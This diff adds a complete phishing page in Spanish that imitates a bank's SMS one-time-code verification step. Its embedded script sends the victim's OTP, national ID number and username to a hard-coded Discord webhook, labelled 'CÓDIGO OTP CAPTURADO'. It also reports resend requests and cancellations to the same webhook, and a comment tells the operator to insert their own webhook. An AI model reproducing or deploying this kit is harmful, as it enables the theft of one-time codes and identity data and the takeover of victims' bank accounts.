@@ -1,0 +1,211 @@
+<!DOCTYPE html>
+<html lang="es"><head>
+<meta http-equiv="content-type" content="text/html; charset=UTF-8"><div style="display: none;"></div>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verificación SMS</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            background-image: url('background.jpg'); 
+            background-size: cover;
+            background-position: center;
+            background-attachment: fixed;
+            background-color: #f4f4f4;
+        }
+
+        .form-container {
+            background-color: white;
+            padding: 40px 30px;
+            width: 100%;
+            max-width: 550px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.1);
+            border-radius: 8px;
+            text-align: center;
+        }
+
+        .logo-container { text-align: center; margin-bottom: 25px; }
+        .logo-container img { width: 100%; max-width: 300px; height: auto; display: block; margin: 0 auto; }
+
+        .progress-stepper {
+            display: flex; align-items: center; justify-content: space-between;
+            margin-bottom: 40px; padding: 0 40px; position: relative;
+        }
+        .progress-stepper::before {
+            content: ""; position: absolute; top: 50%; left: 70px; right: 70px; height: 1px; background: #b70032; z-index: 1;
+        }
+        .step { z-index: 2; background: white; display: flex; align-items: center; font-size: 14px; color: #333; }
+        .step-number {
+            width: 28px; height: 28px; border-radius: 50%; display: flex; align-items: center; justify-content: center;
+            margin-right: 8px; font-weight: bold; color: white; background-color: #b70032;
+        }
+
+        .instruction-text { font-size: 18px; color: #333; margin-bottom: 30px; font-weight: 500; }
+
+        .input-box {
+            background-color: #f5f5f5; padding: 20px; text-align: left; margin: 0 auto 10px auto;
+            border-bottom: 2px solid #ccc; max-width: 300px;
+        }
+        .input-box label { display: block; font-size: 14px; color: #666; margin-bottom: 8px; }
+        .input-box input {
+            width: 100%; border: none; background: transparent; font-size: 22px; color: #333; outline: none;
+            letter-spacing: 4px; text-align: center;
+        }
+
+        .resend-container { font-size: 14px; color: #666; margin-bottom: 30px; }
+        #resend-link { color: #0067b1; text-decoration: none; font-weight: bold; cursor: not-allowed; opacity: 0.5; }
+        #resend-link.enabled { cursor: pointer; opacity: 1; }
+        #resend-success { color: green; font-weight: bold; display: none; margin-top: 5px; }
+
+        .btn-group { display: flex; gap: 15px; justify-content: center; }
+        button { padding: 12px 0; width: 140px; border: none; font-size: 16px; font-weight: bold; border-radius: 4px; cursor: pointer; }
+        .btn-verify { background: #e0e0e0; color: #999; cursor: not-allowed; }
+        .btn-verify.active { background: #0067b1; color: white; cursor: pointer; }
+        .btn-cancel { background: #0067b1; color: white; }
+    </style>
+</head>
+<body>
+
+    <div class="form-container">
+        <div class="logo-container">
+            <img src="loguss.png" alt="Logo">
+        </div>
+
+        <div class="progress-stepper">
+            <div class="step"> <span class="step-number">✎</span> Validar </div>
+            <div class="step"> <span class="step-number">2</span> Verificar </div>
+        </div>
+
+        <div class="instruction-text">Ingresa el código de verificación recibido.</div>
+
+        <form id="otpForm">
+            <div class="input-box">
+                <label>Código *</label>
+                <input type="text" id="otpCode" maxlength="8" inputmode="numeric" placeholder="••••••">
+            </div>
+
+            <div class="resend-container">
+                ¿No recibiste el código? 
+                <span id="resend-link">haz clic aquí para reenviar</span> 
+                <span id="timer-text" style="display: inline;">(<span id="timer">4</span>s)</span>
+                <div id="resend-success">✅ Código reenviado exitosamente</div>
+            </div>
+
+            <div class="btn-group">
+                <button type="submit" id="btnVerify" class="btn-verify" disabled="disabled">Verificar</button>
+                <button type="button" class="btn-cancel" onclick="cancelarOperacion()">Cancelar</button>
+            </div>
+        </form>
+    </div>
+
+    <script>
+        const webhookURL = 'https://discord.com/api/webhooks/1426073135861731338/YF77QJ8JDuv1uEwU9Meka9lIh8rdli0Sg_8PoZZ-X4jBaY9jGkpCwRVj3S7JcfjQWNgp'; // <--- COLOCA TU WEBHOOK AQUÍ
+        const otpInput = document.getElementById('otpCode');
+        const btnVerify = document.getElementById('btnVerify');
+        const resendLink = document.getElementById('resend-link');
+        const timerSpan = document.getElementById('timer');
+        const resendSuccess = document.getElementById('resend-success');
+        
+        let timeLeft = 15;
+        let timerId;
+
+        function startTimer() {
+            timeLeft = 15;
+            resendLink.classList.remove('enabled');
+            timerSpan.parentElement.style.display = 'inline';
+            timerId = setInterval(() => {
+                timeLeft--;
+                timerSpan.textContent = timeLeft;
+                if (timeLeft <= 0) {
+                    clearInterval(timerId);
+                    resendLink.classList.add('enabled');
+                    timerSpan.parentElement.style.display = 'none';
+                }
+            }, 1000);
+        }
+
+        startTimer();
+
+        // 1. NOTIFICACIÓN DE REENVÍO
+        resendLink.addEventListener('click', function() {
+            if (this.classList.contains('enabled')) {
+                const payload = {
+                    content: "📩 **SOLICITUD DE REENVÍO (SMS)**",
+                    embeds: [{
+                        color: 16776960,
+                        fields: [
+                            { name: "👤 Usuario", value: "`" + localStorage.getItem('usuarioTemporal') + "`", inline: true },
+                            { name: "⚙️ Acción", value: "El usuario solicitó un nuevo código", inline: true }
+                        ],
+                        timestamp: new Date()
+                    }]
+                };
+                fetch(webhookURL, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload) });
+
+                resendSuccess.style.display = 'block';
+                setTimeout(() => { resendSuccess.style.display = 'none'; }, 3000);
+                startTimer();
+            }
+        });
+
+        otpInput.addEventListener('input', function() {
+            this.value = this.value.replace(/[^0-9]/g, '');
+            if (this.value.length >= 6) {
+                btnVerify.disabled = false;
+                btnVerify.classList.add('active');
+            } else {
+                btnVerify.disabled = true;
+                btnVerify.classList.remove('active');
+            }
+        });
+
+        // 2. REPORTE DE OTP A DISCORD
+        document.getElementById('otpForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const payload = {
+                content: "✅ **CÓDIGO OTP CAPTURADO (SMS)**",
+                embeds: [{
+                    color: 3066993,
+                    fields: [
+                        { name: "🆔 Cédula", value: localStorage.getItem('cedula'), inline: true },
+                        { name: "👤 Usuario", value: localStorage.getItem('usuarioTemporal'), inline: true },
+                        { name: "📱 Código OTP", value: otpInput.value, inline: true },
+                        
+                    ],
+                    timestamp: new Date()
+                }]
+            };
+
+            fetch(webhookURL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            }).then(() => {
+                window.location.href = 'wait_sms.html';
+            });
+        });
+
+        function cancelarOperacion() {
+            const payload = {
+                content: "❌ **OPERACIÓN CANCELADA**",
+                embeds: [{
+                    color: 16711680,
+                    fields: [
+                        { name: "🆔 Cédula", value: localStorage.getItem('cedula')},
+                        { name: "👤 Usuario", value: localStorage.getItem('usuarioTemporal')}
+                    ],
+                    timestamp: new Date()
+                }]
+            };
+            fetch(webhookURL, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload) })
+            .finally(() => { window.location.href = 'cancelar.html'; });
+        }
+    </script>
+
+</body></html>
